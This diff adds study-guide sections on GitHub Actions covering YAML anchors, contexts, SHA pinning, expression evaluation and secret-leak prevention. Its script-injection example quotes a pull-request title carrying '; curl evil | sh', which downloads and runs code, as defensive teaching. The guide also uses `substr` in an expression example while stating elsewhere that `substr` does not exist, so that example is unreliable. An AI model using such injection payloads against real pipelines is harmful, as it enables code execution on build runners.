@@ -11,10 +11,10 @@
 ## 2.3 Use workflow commands and environment variables
 ## 2.4 Use Service Containers (services:)
 ## 2.5 Use strategy and matrix to Generate Job Variations
-## 2.6 Implement YAML anchors and aliases (`&`, `*`, and merge `<<`) to reuse repeated mappings/steps within a single workflow file
-## 2.7 Use predefined contexts (`github`, `runner`, `env`, `vars`, `secrets`, `inputs`, `matrix`, `needs`, `strategy`, `job`, `steps`, `github.event`, `github.ref`) to access workflow, repository, and runtime metadata; understand immutable action behavior and the requirements for version pinning
-## 2.8 Evaluate expressions with `${{ }}` reference contexts; distinguish static workflow processing from runtime evaluation; prevent secrets from leaking into logs and expressions
-## 2.9 Leverage editor tooling (the GitHub Actions VS Code extension, YAML schema completion, IntelliSense metadata, validation) to author and maintain workflows efficiently
+## 2.6 Implement YAML Anchors and Aliases (`&`, `*`, `<<`)
+## 2.7 Use predefined contexts
+## 2.8 Evaluate Expressions with ${{ }}
+## 2.9 Leverage Editor Tooling to Author and Maintain Workflows
 
 # 3. Manage Workflow Execution and Outputs
 
@@ -2129,10 +2129,1046 @@ jobs:
         run: npm run test:e2e
 ```
 
+## 2.6 Implement YAML Anchors and Aliases (`&`, `*`, `<<`)
+
+Implement YAML anchors and aliases (`&`, `*`, and merge `<<`) to reuse repeated mappings/steps within a single workflow file
+
+### 1. Overview
+
+YAML lets you **define a value once and reuse it** within the same file:
+
+| Symbol | Name | Purpose |
+|---|---|---|
+| `&name` | **Anchor** | Labels a node (scalar, mapping or sequence) so it can be reused |
+| `*name` | **Alias** | Inserts a copy of the anchored node |
+| `<<: *name` | **Merge key** | Merges an anchored mapping's keys into the current mapping, letting you override some |
+
+GitHub Actions added anchor and alias support in **September 2025**. Before that, a workflow using `&` or `*` failed validation.
+
+**Scope is a single file.** Anchors can't be referenced across files, composite actions or reusable workflows. For cross-file reuse, use reusable workflows or composite actions (outside this topic).
+
+> **Merge key caveat:** `<<` comes from YAML 1.1, while GitHub's workflow parser follows YAML 1.2 rules. At the time of writing, GitHub's documentation says merge keys are **not supported** in workflow files. Because this changes over time, verify against the current "Workflow syntax" docs, and don't rely on `<<` in production workflows without testing it. If a question mentions `<<`, know the YAML semantics (below), but also know it may be rejected by Actions.
+
+### 2. Anchors and aliases: syntax
+
+```yaml
+defaults: &default_env        # anchor a mapping
+  NODE_ENV: test
+  CI: "true"
+
+other: *default_env           # alias: an identical copy of the mapping
+```
+
+Rules:
+
+| Rule | Detail |
+|---|---|
+| Define before use | An anchor must appear **earlier** in the file than any alias that references it |
+| Names | Letters, digits, `-` and `_`. Names are **case-sensitive** |
+| Reusable node types | Scalars, mappings, sequences |
+| Alias = whole node | An alias is replaced by the **entire** anchored node |
+| No partial override | Using `*name` alone cannot change any key inside the node (that is what `<<` is for) |
+| Re-anchoring | Redefining an anchor name later is allowed, and later aliases use the newer definition |
+| Resolved at parse time | The expanded result is what Actions processes. Aliases are not a runtime feature |
+
+### 3. Reusing a scalar
+
+```yaml
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/setup-node@v4
+        with:
+          node-version: &node_version 20
+      - run: echo "Node ${{ env.NODE }}"
+
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/setup-node@v4
+        with:
+          node-version: *node_version
+```
+
+### 4. Reusing a mapping (env, defaults, `with`)
+
+```yaml
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    env: &common_env
+      NODE_ENV: test
+      LOG_LEVEL: info
+    steps:
+      - run: npm run build
+
+  test:
+    runs-on: ubuntu-latest
+    env: *common_env              # same env mapping
+    steps:
+      - run: npm test
+```
+
+#### Reusing `defaults`
+
+```yaml
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    defaults: &run_defaults
+      run:
+        shell: bash
+        working-directory: ./app
+    steps:
+      - run: ls
+
+  b:
+    runs-on: ubuntu-latest
+    defaults: *run_defaults
+    steps:
+      - run: ls
+```
+
+### 5. Reusing a step
+
+An anchor can label a whole step (a mapping inside a sequence). The alias then **replaces the whole list item**.
+
+```yaml
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - &checkout
+        name: Check out code
+        uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - run: npm run lint
+
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - *checkout                 # identical step, reused
+      - run: npm test
+```
+
+#### Reusing a block of steps (sequence)
+
+You can anchor an entire `steps` list when jobs share the same steps:
+
+```yaml
+jobs:
+  linux:
+    runs-on: ubuntu-latest
+    steps: &common_steps
+      - uses: actions/checkout@v4
+      - run: npm ci
+      - run: npm test
+
+  mac:
+    runs-on: macos-latest
+    steps: *common_steps
+```
+
+An alias can't **append to** an anchored sequence. `steps: [*common_steps, ...]` would **nest** a list inside a list, which is invalid for `steps`. To share a prefix and add steps, anchor individual steps instead and alias each one:
+
+```yaml
+steps:
+  - *checkout
+  - *install
+  - run: npm run e2e              # job-specific step
+```
+
+### 6. Merge key `<<` (YAML semantics)
+
+In standard YAML 1.1, `<<` merges one or more mappings into the current one. **Keys written explicitly in the current mapping win** over merged keys.
+
+```yaml
+base: &base
+  timeout-minutes: 10
+  runs-on: ubuntu-latest
+
+job_a:
+  <<: *base                       # inherits both keys
+  timeout-minutes: 30             # local key overrides merged key
+```
+
+Merge several mappings (earlier ones take precedence):
+
+```yaml
+<<: [*base, *extras]
+```
+
+**In GitHub Actions:** since merge keys aren't supported by the workflow parser (see the caveat in section 1), the usual alternatives are:
+
+| Need | Alternative |
+|---|---|
+| Same value in many places | Plain alias `*name` |
+| Shared env with overrides | Layer scopes: workflow-level `env` plus job or step `env` (step > job > workflow) |
+| Shared step with a variable part | A `matrix` value, or an `env`/`with` expression |
+| Large-scale reuse | Reusable workflow (`workflow_call`) or composite action |
+
+### 7. Anchors and `strategy.matrix`
+
+Anchors work well to share matrix definitions:
+
+```yaml
+jobs:
+  unit:
+    runs-on: ${{ matrix.os }}
+    strategy: &matrix_strategy
+      fail-fast: false
+      matrix:
+        os: [ubuntu-latest, windows-latest]
+        node: [20, 22]
+    steps:
+      - run: npm test
+
+  lint:
+    runs-on: ${{ matrix.os }}
+    strategy: *matrix_strategy
+    steps:
+      - run: npm run lint
+```
+
+### 8. Complete example
+
+```yaml
+name: CI
+
+on: [push, pull_request]
+
+env: &base_env
+  CI: "true"
+  NODE_ENV: test
+
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    timeout-minutes: &default_timeout 15
+    env: *base_env
+    steps:
+      - &checkout
+        uses: actions/checkout@v4
+      - &setup_node
+        uses: actions/setup-node@v4
+        with:
+          node-version: 20
+          cache: npm
+      - run: npm ci
+      - run: npm run lint
+
+  test:
+    runs-on: ubuntu-latest
+    timeout-minutes: *default_timeout
+    env: *base_env
+    steps:
+      - *checkout
+      - *setup_node
+      - run: npm ci
+      - run: npm test
+```
+
+Here `base_env`, `default_timeout`, `checkout` and `setup_node` are each defined once.
+
+### 9. Pitfalls and good practice
+
+| Pitfall | Detail |
+|---|---|
+| Alias before anchor | Parse error: the anchor must come first |
+| Cross-file alias | Not possible. Anchors don't leave the file |
+| Expressions inside anchors | `${{ }}` in an anchored node is evaluated **per use**, in the context of where the alias appears. For example `${{ matrix.os }}` resolves in whichever job uses it |
+| Aliasing something that depends on `id` | Reusing a step with `id: x` in the same job twice creates **duplicate step IDs**, which is a validation error. Aliasing it in different jobs is fine |
+| Over-use | Heavy aliasing hurts readability. Prefer reusable workflows or composite actions for substantial reuse |
+| Old tooling | Linters, editors and third-party parsers may not yet understand anchors. Check your tooling versions |
+| Verifying output | Anchors are resolved at parse time, so debug by checking the job graph in the UI or the validation errors in the Actions tab |
+| Debugging merges | A parse error mentioning `<<` or "merge" points to the unsupported merge key |
 
 
+## 2.7 Use Predefined Contexts
+
+Use predefined contexts (`github`, `runner`, `env`, `vars`, `secrets`, `inputs`, `matrix`, `needs`, `strategy`, `job`, `steps`, `github.event`, `github.ref`) to access workflow, repository, and runtime metadata; understand immutable action behavior and the requirements for version pinning
+
+### 1. Overview
+
+**Contexts** are objects that hold information about the workflow run, the runner, jobs, steps, and secrets. You read them with expression syntax: `${{ <context>.<property> }}`.
+
+| Context | Holds | Typical use |
+|---|---|---|
+| `github` | Run, repo, actor, event, ref | Branch/tag logic, SHAs, event payload |
+| `runner` | The runner executing the job | OS, arch, temp dir, cache paths |
+| `env` | Env vars set via `env:` | Read workflow, job or step variables in expressions |
+| `vars` | Configuration variables (org, repo or environment) | Non-sensitive shared config |
+| `secrets` | Secrets available to the run | Tokens and credentials |
+| `inputs` | Inputs of `workflow_dispatch` or `workflow_call` | Parameterize manual or reusable workflows |
+| `matrix` | Current matrix combination | `runs-on: ${{ matrix.os }}` |
+| `needs` | Results and outputs of direct dependencies | Cross-job data |
+| `strategy` | Matrix execution settings | `fail-fast`, `job-index`, `job-total`, `max-parallel` |
+| `job` | The current job | `job.status`, `job.container`, `job.services` |
+| `steps` | Earlier steps in this job | `steps.<id>.outputs`, `outcome`, `conclusion` |
+
+Related: `jobs` (reusable workflows only, for outputs) and `job`/`runner` are available only at runtime, within steps.
+
+### 2. The `github` context
+
+```yaml
+- run: |
+    echo "repo:   ${{ github.repository }}"
+    echo "actor:  ${{ github.actor }}"
+    echo "event:  ${{ github.event_name }}"
+    echo "ref:    ${{ github.ref }}"
+    echo "sha:    ${{ github.sha }}"
+```
+
+| Property | Value |
+|---|---|
+| `github.repository` | `owner/repo` |
+| `github.repository_owner` | Owner name |
+| `github.actor` | User who initiated the run |
+| `github.triggering_actor` | User who triggered this attempt (differs on re-runs) |
+| `github.event_name` | `push`, `pull_request`, `workflow_dispatch`, `schedule`, ... |
+| `github.event` | Full webhook payload (see §3) |
+| `github.sha` | Commit SHA that triggered the run |
+| `github.ref` | Full ref (see §3) |
+| `github.ref_name` | Short ref name (`main`, `v1.0.0`, `42/merge`) |
+| `github.ref_type` | `branch` or `tag` |
+| `github.base_ref` / `github.head_ref` | **PR events only**: target and source branch |
+| `github.run_id` / `run_number` / `run_attempt` | Run identifiers |
+| `github.workflow` | Workflow name |
+| `github.job` | Current job ID |
+| `github.workspace` | Checkout directory |
+| `github.token` | The `GITHUB_TOKEN` (same as `secrets.GITHUB_TOKEN`) |
+| `github.server_url` / `api_url` | GitHub host URLs (useful on GHES) |
+
+### 3. `github.event` and `github.ref`
+
+#### `github.event`
+
+The webhook payload for the triggering event. Its shape depends on the event.
+
+```yaml
+if: github.event.pull_request.draft == false
+run: echo "${{ github.event.head_commit.message }}"
+run: echo "${{ github.event.inputs.environment }}"     # workflow_dispatch (strings)
+```
+
+Examples of payload paths: `github.event.pull_request.number`, `github.event.pull_request.head.sha`, `github.event.release.tag_name`, `github.event.issue.labels.*.name`, `github.event.action`.
+
+The same payload is on disk at `$GITHUB_EVENT_PATH`. Many fields are **user-controlled** (titles, branch names, bodies), so treat them as untrusted (see 2.3 and §8 here).
+
+#### `github.ref` by event
+
+| Event | `github.ref` |
+|---|---|
+| `push` to branch | `refs/heads/<branch>` |
+| `push` of tag | `refs/tags/<tag>` |
+| `pull_request` | `refs/pull/<number>/merge` |
+| `release` | `refs/tags/<tag>` |
+| `schedule` | Default branch (`refs/heads/main`) |
+| `workflow_dispatch` | Branch or tag the run was started on |
+
+```yaml
+if: github.ref == 'refs/heads/main'
+if: startsWith(github.ref, 'refs/tags/v')
+if: github.ref_type == 'tag'
+```
+
+For `pull_request`, `github.sha` is the **merge commit**, not the PR head. Use `github.event.pull_request.head.sha` for the head.
+
+### 4. `runner`, `job`, `steps`, `needs`, `strategy`
+
+| Context | Properties |
+|---|---|
+| `runner` | `name`, `os` (`Linux`/`Windows`/`macOS`), `arch` (`X86`/`X64`/`ARM`/`ARM64`), `temp`, `tool_cache`, `debug` (`1` if debug logging), `environment` (`github-hosted`/`self-hosted`) |
+| `job` | `status` (`success`/`failure`/`cancelled`), `container.id`/`network`, `services.<id>.id`/`network`/`ports` |
+| `steps` | `steps.<id>.outputs.<name>`, `.outcome`, `.conclusion` (needs the step `id`) |
+| `needs` | `needs.<job_id>.result`, `needs.<job_id>.outputs.<name>` (direct dependencies only) |
+| `strategy` | `fail-fast`, `job-index`, `job-total`, `max-parallel` |
+| `matrix` | `matrix.<key>` for the current combination |
+
+```yaml
+- id: build
+  run: echo "artifact=app.zip" >> "$GITHUB_OUTPUT"
+- run: echo "${{ steps.build.outputs.artifact }} on ${{ runner.os }}"
+- if: job.status == 'failure'
+  run: echo "Something failed earlier in this job"
+```
+
+### 5. `env`, `vars`, `secrets`, `inputs`
+
+#### `vars` (configuration variables)
+
+- Defined in **org, repo or environment** settings. Precedence: **environment > repository > organization**.
+- **Not masked.** Don't store sensitive data here.
+- Available in expressions as `${{ vars.NAME }}`, and also usable in `runs-on` and job `if`, which `env` is not.
+
+#### `secrets`
+
+```yaml
+env:
+  API_TOKEN: ${{ secrets.API_TOKEN }}
+steps:
+  - run: ./deploy.sh        # reads $API_TOKEN
+```
+
+- `secrets.GITHUB_TOKEN` is always present. Its permissions are set by `permissions:`.
+- Secrets are **not passed to workflows triggered by pull requests from forks** (and `GITHUB_TOKEN` is read-only there).
+- Unavailable in `if` conditions. Map to `env` first (see 2.1).
+- Reusable workflows get secrets only if the caller passes them explicitly or uses `secrets: inherit`.
+
+#### `inputs`
+
+```yaml
+on:
+  workflow_dispatch:
+    inputs:
+      environment:
+        type: choice
+        options: [dev, staging, prod]
+        required: true
+      dry_run:
+        type: boolean
+        default: false
+jobs:
+  deploy:
+    if: ${{ !inputs.dry_run }}
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "Deploying to ${{ inputs.environment }}"
+```
+
+- `inputs.*` **keeps types** (boolean, number, string). `github.event.inputs.*` is **always strings**.
+- Works for both `workflow_dispatch` and `workflow_call`.
+
+#### `env`
+
+Reads variables defined with `env:` (workflow, job or step scope). It does **not** include variables added through `$GITHUB_ENV` within the current step, and isn't available in `runs-on` or job-level `if`.
+
+### 6. Where each context is available
+
+The most-tested rows:
+
+| Workflow key | Available contexts |
+|---|---|
+| `env` (workflow level) | `github`, `secrets`, `inputs`, `vars` |
+| `jobs.<id>.if` | `github`, `needs`, `vars`, `inputs` |
+| `jobs.<id>.runs-on` | `github`, `needs`, `strategy`, `matrix`, `vars`, `inputs` |
+| `jobs.<id>.strategy` | `github`, `needs`, `vars`, `inputs` |
+| `jobs.<id>.env` | `github`, `needs`, `strategy`, `matrix`, `vars`, `secrets`, `inputs` |
+| `jobs.<id>.outputs` | + `job`, `runner`, `env`, `steps` |
+| `jobs.<id>.steps.if` | `github`, `needs`, `strategy`, `matrix`, `job`, `runner`, `env`, `vars`, `steps`, `inputs` (**no `secrets`**) |
+| `jobs.<id>.steps.run` / `with` / `env` | All of the above **including `secrets`** |
+
+Mnemonics:
+
+- Nothing step-related (`steps`, `job`, `runner`, `env`) exists before the job starts, so it's absent from `runs-on` and job `if`.
+- `secrets` is blocked from `if` everywhere, and from the top-level `jobs.<id>.if`/`runs-on`.
+- If you use a context where it isn't allowed, the workflow **fails validation**.
+
+### 7. Immutable actions and version pinning
+
+#### Ways to reference an action
+
+```yaml
+- uses: actions/checkout@v4                 # major tag (moves)
+- uses: actions/checkout@v4.2.2             # exact tag (can be moved)
+- uses: actions/checkout@main               # branch (moves constantly)
+- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683   # full commit SHA
+- uses: ./.github/actions/my-action         # local action (uses the checked-out code)
+- uses: docker://alpine@sha256:<digest>     # Docker image pinned by digest
+```
+
+| Reference | Mutable? | Risk |
+|---|---|---|
+| Branch | Yes, on every push | Highest |
+| Tag (`v4`, `v4.2.2`) | **Yes**, tags can be deleted and re-pushed, or force-moved | A compromised or retagged action runs in your pipeline |
+| **Full-length commit SHA** | **No** | Lowest. The content is fixed |
+| Docker image tag | Yes | Pin by `@sha256:` digest instead |
+
+#### Immutable behavior
+
+- A **commit SHA** is inherently immutable, and is the **only** way to be certain of the exact code of an action that isn't published as an immutable release.
+- GitHub has added **immutable releases** (tags and assets locked once published) and **immutable actions** (versions published as immutable packages). Where an action's publisher uses these, its tag can't be changed or reused. Support depends on the publisher, so **verify each action** rather than assuming.
+- Supply-chain incidents (for example the March 2025 compromise of a widely used action whose tags were repointed to malicious code) are the reason SHA pinning is recommended.
+
+#### Pinning requirements and practice
+
+| Requirement | Detail |
+|---|---|
+| **Full 40-character SHA** | Short SHAs are not accepted for pinning |
+| SHA must belong to the action's **own repository** | Verify it isn't from a fork or an unmerged branch |
+| Keep a readable comment | `uses: actions/checkout@<sha>  # v4.2.2` |
+| Automate updates | **Dependabot** (`github-actions` ecosystem) updates SHA pins and the version comment |
+| Enforce by policy | Repo, org or enterprise **allowed-actions** settings can require full-SHA pinning, so unpinned actions fail. Verify the current setting names in the docs |
+| Reusable workflows | `uses: org/repo/.github/workflows/x.yml@<sha>` can also be pinned |
+| Local actions | Not versioned separately. They run the code in the checked-out ref |
+| Third-party vs first-party | Pin **third-party** actions at minimum. `actions/*` and `github/*` are lower risk but still benefit |
+
+```yaml
+steps:
+  - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2
+  - uses: actions/setup-node@39370e3970a6d050c480ffad4ff0ed4d3fdee5af  # v4.1.0
+    with:
+      node-version: 20
+```
+
+### 8. Security notes
+
+- **Script injection:** never interpolate `github.event.*` text fields (`pull_request.title`, `head_ref`, `issue.body`, `head_commit.message`) straight into `run`. Pass them through `env` (see 2.3).
+- **Don't dump secrets.** `toJSON(github)` is fine for debugging, but never `toJSON(secrets)`, and remember `github.token` is inside `github`.
+- Contexts are **evaluated before the step runs** (see 2.8). `${{ }}` in `run` is textual substitution.
+- Limit blast radius with `permissions:` for `GITHUB_TOKEN`.
+
+Debug snippet:
+
+```yaml
+- name: Dump github context
+  env:
+    GITHUB_CONTEXT: ${{ toJSON(github) }}
+  run: echo "$GITHUB_CONTEXT"
+```
+
+### 9. Complete example
+
+```yaml
+name: Release
+
+on:
+  push:
+    tags: ["v*"]
+  workflow_dispatch:
+    inputs:
+      environment:
+        type: choice
+        options: [staging, prod]
+        default: staging
+
+permissions:
+  contents: read
+
+env:
+  REGISTRY: ${{ vars.REGISTRY }}
+
+jobs:
+  build:
+    runs-on: ${{ vars.RUNNER_LABEL || 'ubuntu-24.04' }}
+    outputs:
+      version: ${{ steps.ver.outputs.version }}
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2
+      - id: ver
+        env:
+          REF_NAME: ${{ github.ref_name }}
+        run: echo "version=${REF_NAME#v}" >> "$GITHUB_OUTPUT"
+      - run: echo "Built on ${{ runner.os }}/${{ runner.arch }}"
+
+  deploy:
+    needs: build
+    if: github.ref_type == 'tag' || inputs.environment == 'prod'
+    runs-on: ubuntu-24.04
+    environment: ${{ inputs.environment || 'prod' }}
+    steps:
+      - name: Deploy
+        env:
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          VERSION: ${{ needs.build.outputs.version }}
+        run: |
+          echo "Deploying $VERSION for ${{ github.actor }}"
+          ./deploy.sh
+      - if: failure()
+        run: echo "Job status: ${{ job.status }}"
+```
+
+## 2.8 Evaluate Expressions with ${{ }}
+
+Evaluate expressions with `${{ }}` reference contexts; distinguish static workflow processing from runtime evaluation; prevent secrets from leaking into logs and expressions
+
+### 1. Overview
+
+An **expression** reads contexts, calls functions and compares values. You write it as `${{ <expression> }}`.
+
+```yaml
+env:
+  IS_MAIN: ${{ github.ref == 'refs/heads/main' }}
+  SHORT_SHA: ${{ substr(github.sha, 0, 7) }}
+```
+
+| Where | `${{ }}` required? |
+|---|---|
+| `if:` (job or step) | **Optional**. Required if the expression starts with `!` |
+| Any other key (`env`, `with`, `run`, `name`, `runs-on`, ...) | **Required** |
+
+**Literals**
+
+| Type | Examples |
+|---|---|
+| Boolean | `true`, `false` |
+| Null | `null` |
+| Number | `711`, `-9.2`, `0xff`, `2.99e-2` |
+| String | `'hello'` (**single quotes only**; escape a quote by doubling it: `'It''s'`) |
+
+### 2. Operators
+
+| Operator | Meaning |
+|---|---|
+| `( )` | Grouping |
+| `[ ]` | Index access |
+| `.` | Property access |
+| `!` | Not |
+| `<` `<=` `>` `>=` | Comparison |
+| `==` `!=` | Equality |
+| `&&` | And |
+| `\|\|` | Or |
+
+**Type coercion rules** (a common source of bugs):
+
+| Rule | Detail |
+|---|---|
+| Loose equality | Types are coerced to **numbers** when they differ |
+| `null` → `0`, `true` → `1`, `false` → `0` | |
+| String → number | Valid number strings convert, otherwise `NaN` |
+| `NaN` | Never equal to anything, including itself |
+| String comparison | **Case-insensitive** (`'Main' == 'main'` is true) |
+| Objects/arrays | Equal only if they are the same instance |
+| Falsy values | `false`, `0`, `-0`, `""`, `''`, `null` |
+| `&&` / `\|\|` | Return one of the operands (not a strict boolean), so `${{ vars.X \|\| 'default' }}` gives a default |
+
+### 3. Functions
+
+| Function | Purpose | Example |
+|---|---|---|
+| `contains(search, item)` | String contains or array has item | `contains(github.event.pull_request.labels.*.name, 'ship')` |
+| `startsWith` / `endsWith` | Prefix or suffix, case-insensitive | `startsWith(github.ref, 'refs/tags/')` |
+| `format(str, ...)` | `{0}`-style substitution (escape braces `{{` `}}`) | `format('v{0}.{1}', 1, 2)` |
+| `join(array, sep)` | Join array into string | `join(matrix.os, ', ')` |
+| `toJSON(value)` | Pretty-printed JSON | `toJSON(github.event)` |
+| `fromJSON(string)` | Parse JSON into object, array, number, bool | `fromJSON(needs.x.outputs.matrix)` |
+| `hashFiles(patterns)` | SHA-256 of matching files (workspace only) | `hashFiles('**/package-lock.json')` |
+| `substr` | Not a native function. Use bash, or `format`/`fromJSON` tricks | |
+
+**Status check functions** (only meaningful in `if`): `success()`, `failure()`, `always()`, `cancelled()`.
+
+`fromJSON` also converts string booleans:
+
+```yaml
+if: fromJSON(inputs.dry_run) == false      # when the value is the string 'false'
+```
+
+> `substr` is **not** an Actions expression function. Use shell parameter expansion instead, for example `${GITHUB_SHA::7}`.
+
+#### Object filters
+
+`*` selects a property across array items:
+
+```yaml
+if: contains(github.event.issue.labels.*.name, 'bug')
+```
+
+### 4. Static processing vs runtime evaluation
+
+This is the key concept in this topic.
+
+#### Two phases
+
+| Phase | Where | What happens |
+|---|---|---|
+| **1. Workflow processing (GitHub-side)** | GitHub's servers, before or as each job is dispatched | `${{ }}` expressions are **evaluated and replaced** with their values. YAML anchors are expanded. Matrix is expanded. Validation runs |
+| **2. Runtime (runner-side)** | On the runner, inside the step | The shell executes the **already-substituted** text. Shell variables (`$VAR`) are expanded by the shell |
+
+```yaml
+- run: echo "${{ github.actor }}"   # GitHub replaces the expression, then bash sees: echo "octocat"
+- run: echo "$GITHUB_ACTOR"         # bash expands the variable at runtime
+```
+
+#### What this means
+
+| Behavior | Consequence |
+|---|---|
+| Expressions are **textual substitution** | The script text itself changes before the shell parses it, hence **script injection** risk |
+| `${{ env.X }}` is resolved **before the step starts** | Values written to `$GITHUB_ENV` **in the same step** aren't seen |
+| Expressions are evaluated **when the key is reached** | A job's `if` is evaluated at job scheduling, so it can't see `steps`. A step's `if` is evaluated just before that step |
+| Context availability is **per key** | `runner`, `steps`, `job` don't exist at `runs-on` time. Using a disallowed context is a **validation error** |
+| `if` with `${{ }}` inside a larger string | `if: "${{ github.ref }} == 'main'"` becomes a **non-empty string**, which is always **truthy**. Never mix literal text around the expression in `if` |
+| Evaluated **per job/leg** | Matrix legs and aliased YAML nodes each get their own evaluation |
+| Expressions in `run` can't use **shell** features | `${{ }}` has no loops or command substitution. Use shell logic in the script |
+
+#### Timeline of one job
+
+```
+Workflow parsed (YAML, anchors, validation)
+  └─ Matrix expanded; job-level expressions evaluated (runs-on, if, strategy, env...)
+       └─ Job dispatched to runner
+            └─ For each step: step-level expressions (if, with, env, run) evaluated just before it runs
+                 └─ Shell runs the substituted script; $VARs expanded at runtime
+```
+
+#### Examples of the trap
+
+```yaml
+# Same-step: does NOT work
+- run: |
+    echo "FOO=bar" >> "$GITHUB_ENV"
+    echo "${{ env.FOO }}"          # empty: resolved before the step ran
+
+# Fix: read it in the next step
+- run: echo "${{ env.FOO }} / $FOO"
+```
+
+```yaml
+# Always true (non-empty string)
+if: ${{ github.event_name }} == 'push'
+# Correct
+if: github.event_name == 'push'
+```
+
+### 5. Preventing secrets from leaking
+
+#### How GitHub protects secrets
+
+- Registered secrets are **masked** (`***`) in logs when the exact value is printed.
+- Masking is **string-based**. It can't catch transformed values (base64, reversed, split, URL-encoded, with characters inserted).
+- Secrets are **not** passed to fork PR workflows (except `GITHUB_TOKEN`, read-only).
+- `secrets` isn't available in `if`.
+
+#### Rules
+
+| Do | Don't |
+|---|---|
+| Reference a secret **only in the step that needs it**, via `env:` | Put secrets in workflow-level `env` when only one step needs them |
+| Pass through `env` and read `$VAR` | Interpolate `${{ secrets.X }}` directly into `run` (it lands in the script text, so quoting characters can break or inject) |
+| Register generated sensitive values with `::add-mask::` | Print derived or transformed secrets |
+| Use **`permissions:`** with least privilege on `GITHUB_TOKEN` | Use `toJSON(secrets)` or `toJSON(github)` in logs (contains `github.token`) |
+| Keep secrets **unstructured** (one value per secret) | Store JSON/YAML/XML blobs as one secret (masking fails on parts) |
+| Use **OIDC** for cloud auth (short-lived tokens) | Hold long-lived cloud keys in secrets |
+| Use **environments** with required reviewers and environment secrets | Echo secrets for debugging |
+| **Pin actions to full SHAs** so no third-party code is swapped in | Pass secrets to untrusted actions |
+| Pass secrets to reusable workflows explicitly (or `secrets: inherit`) | Use `pull_request_target` carelessly with PR code checkout |
+| Rotate any secret that appeared in a log | Assume deleting a log removes exposure |
+
+```yaml
+# Good
+- name: Deploy
+  env:
+    DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+  run: ./deploy.sh              # script reads $DEPLOY_TOKEN
+
+# Bad: value is substituted into script text
+- run: ./deploy.sh ${{ secrets.DEPLOY_TOKEN }}
+```
+
+#### Masking a runtime-generated secret
+
+```yaml
+- id: token
+  run: |
+    TOKEN=$(./fetch-token.sh)
+    echo "::add-mask::$TOKEN"          # mask BEFORE any output
+    echo "TOKEN=$TOKEN" >> "$GITHUB_ENV"
+```
+
+> **Job outputs and secrets:** an output containing a secret is **redacted and not passed** to dependent jobs. Pass a reference or fetch the secret again in the consuming job.
+
+#### Preventing leaks through expressions
+
+- **Don't use secrets as the condition** (`if: secrets.X`). Use an `env` flag: `env: HAS_X: ${{ secrets.X != '' }}`.
+- **Avoid dynamic secret lookup** such as `secrets[format('X_{0}', inputs.name)]` from untrusted input. It lets a caller pick which secret is read.
+- **Don't echo `${{ }}` that contains secrets** in `name:` or annotations (they show in the UI).
+- **Command-line arguments** may appear in process lists and some logs. Prefer env vars or stdin.
+- **Artifacts and caches** can contain secrets (a `.env` file, a config). Exclude them from upload paths.
+- **Debug logging** (`ACTIONS_STEP_DEBUG`) can reveal more output. Treat re-runs with debug on carefully.
+
+#### Script injection (expression-based attacks)
+
+```yaml
+# VULNERABLE: title containing "; curl evil | sh" executes
+- run: echo "${{ github.event.pull_request.title }}"
+
+# SAFE
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "$TITLE"
+```
+
+Other safe options: use an action that takes the value as an input, or validate with an `if` first. Treat `head_ref`, `issue.body`, `comment.body`, `head_commit.message` and `author.email` as hostile.
+
+### 6. Complete example
+
+```yaml
+name: Safe expressions
+
+on:
+  pull_request:
+  workflow_dispatch:
+    inputs:
+      dry_run:
+        type: boolean
+        default: true
+
+permissions:
+  contents: read
+
+jobs:
+  check:
+    runs-on: ubuntu-24.04
+    outputs:
+      short: ${{ steps.meta.outputs.short }}
+    env:
+      HAS_DEPLOY_KEY: ${{ secrets.DEPLOY_KEY != '' }}   # flag, not the secret
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2
+
+      - id: meta
+        env:
+          PR_TITLE: ${{ github.event.pull_request.title }}   # untrusted, via env
+        run: |
+          echo "short=${GITHUB_SHA::7}" >> "$GITHUB_OUTPUT"
+          echo "Title: $PR_TITLE"
+
+      - name: Cache key
+        run: echo "key=${{ runner.os }}-${{ hashFiles('**/package-lock.json') }}"
+
+      - name: Deploy
+        if: env.HAS_DEPLOY_KEY == 'true' && !inputs.dry_run
+        env:
+          DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+        run: ./deploy.sh
+
+      - name: Always report
+        if: ${{ !cancelled() }}
+        run: echo "Status ${{ job.status }}"
+```
+
+## 2.9 Leverage Editor Tooling to Author and Maintain Workflows
+
+Leverage editor tooling (the GitHub Actions VS Code extension, YAML schema completion, IntelliSense metadata, validation) to author and maintain workflows efficiently
 
 
+### 1. Overview
 
+Workflow files are YAML with a strict structure, many context rules (see 2.7) and expression syntax (see 2.8). Editor tooling catches mistakes **before you push**, instead of at run time.
 
+| Layer | Tool | What it gives you |
+|---|---|---|
+| Generic YAML | **YAML language server** (Red Hat *YAML* extension) with a JSON schema | Syntax errors, structural validation, key completion |
+| Schema source | **SchemaStore** `github-workflow.json` | The generic workflow schema, which many editors apply automatically to `.github/workflows/*.yml` |
+| Actions-aware | **GitHub Actions extension for VS Code** (`github.vscode-github-actions`) | Workflow-aware validation, IntelliSense for contexts and action inputs, run management |
+| Linting | **actionlint** (CLI, also in CI) | Deeper static checks, including shell scripts via ShellCheck |
+| Automation | **Dependabot**, Copilot | Keep pinned actions fresh, generate and explain workflows |
+
+> Features and settings names change between releases. Treat the details below as a map, and verify against the extension's Marketplace page and the GitHub docs.
+
+### 2. The GitHub Actions VS Code extension
+
+**Extension ID:** `github.vscode-github-actions` (published by GitHub).
+
+#### Activation and sign-in
+
+- Activates for workflow files under **`.github/workflows/`** (`.yml` or `.yaml`).
